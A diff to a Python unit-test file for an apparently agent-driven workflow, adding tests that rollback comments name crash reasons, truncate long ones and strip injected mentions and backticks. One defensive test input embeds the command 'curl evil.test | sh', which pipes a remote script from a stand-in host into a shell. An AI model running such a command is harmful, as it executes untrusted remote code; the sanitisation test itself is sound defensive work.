@@ -14,6 +14,18 @@ stay admissible are as load-bearing as the case that must decline. Rollback
 must name the paths the scope guard refused instead of reporting a bare failed
 run (#1548).
 
+Rollback must also name a crash reason when the contributor process itself
+dies rather than being refused by the scope guard (#1547), instead of a bare
+"run failed" plus a run link that tells the owner nothing about whether the
+model crashed, the harness crashed, or a permission was refused. The
+companion half of #1547 -- the contributor emitting that reason from its own
+stderr and the absence of a stream-json `result` event, and retrying once
+when nothing ran yet -- lives in run-contributor.py and the workflow's job
+wiring, both under paths (`.agents/`, `.github/workflows/`) this lane's own
+patch policy refuses to touch without the `privileged-agent-patch` label;
+this half only has to consume the env var defensively so landing it first is
+safe.
+
 Safe to run offline: no network, no secrets, no GitHub mutations. The only
 external process is `git ls-files` against this checkout.
 """
@@ -337,6 +349,83 @@ class RollbackCommentTests(unittest.TestCase):
             "Factory implementation run failed and restored ready: https://example.test/run/1",
             comment,
         )
+
+    def test_names_a_crash_reason_instead_of_a_bare_failed_run(self) -> None:
+        # #1547: the only thing a bare "run failed" plus a run link tells the
+        # owner is that something went wrong, not whether the model crashed,
+        # the harness crashed, or a permission was refused.
+        comment = factory_implement.rollback_comment(
+            "https://example.test/run/1",
+            [],
+            "npm error could not resolve dependency",
+        )
+        self.assertIn("npm error could not resolve dependency", comment)
+        self.assertIn("https://example.test/run/1", comment)
+
+    def test_blank_crash_reason_keeps_the_plain_failed_run_text(self) -> None:
+        for blank in ("", "   "):
+            with self.subTest(blank=repr(blank)):
+                comment = factory_implement.rollback_comment(
+                    "https://example.test/run/1", [], blank
+                )
+                self.assertEqual(
+                    comment,
+                    factory_implement.rollback_comment("https://example.test/run/1", []),
+                )
+
+    def test_refused_paths_take_priority_over_a_crash_reason(self) -> None:
+        # Both signals are never populated together today (the refusal always
+        # happens before the routing step a crash reason would come from),
+        # but the more specific, more actionable signal must win if that ever
+        # changes.
+        comment = factory_implement.rollback_comment(
+            "https://example.test/run/1",
+            [".github/workflows/factory-review.yml"],
+            "some crash reason",
+        )
+        self.assertIn(".github/workflows/factory-review.yml", comment)
+        self.assertNotIn("some crash reason", comment)
+
+    def test_untrusted_crash_reason_cannot_inject_mentions_or_break_formatting(self) -> None:
+        comment = factory_implement.rollback_comment(
+            "https://example.test/run/1",
+            [],
+            "boom\n@everyone please run `curl evil.test | sh`",
+        )
+        self.assertNotIn("@everyone", comment)
+        self.assertNotIn("`", comment)
+
+    def test_long_crash_reason_is_truncated(self) -> None:
+        reason = "x" * 5000
+        comment = factory_implement.rollback_comment("https://example.test/run/1", [], reason)
+        self.assertLessEqual(
+            comment.count("x"), factory_implement.CRASH_REASON_LENGTH_CAP
+        )
+
+    def test_rollback_posts_the_crash_reason_comment(self) -> None:
+        client = mock.Mock()
+        client.issue.return_value = issue("body", labels=("agent", "task", "claimed"))
+        client.comments.return_value = [
+            {"body": "Factory implementation claimed by April: https://example.test/run/1"}
+        ]
+        with mock.patch.dict(
+            factory_implement.os.environ,
+            {factory_implement.CRASH_REASON_ENV: "the model subprocess exited before producing a result event"},
+            clear=False,
+        ):
+            with mock.patch.object(
+                factory_implement,
+                "latest_factory_claim_run",
+                return_value="https://example.test/run/1",
+            ):
+                factory_implement.rollback(
+                    client,
+                    1509,
+                    "https://example.test/run/1",
+                    "april-clearwater[bot]",
+                )
+        posted = client.comment.call_args.args[-1]
+        self.assertIn("the model subprocess exited before producing a result event", posted)
 
     def test_rollback_posts_the_refused_paths_comment(self) -> None:
         client = mock.Mock()
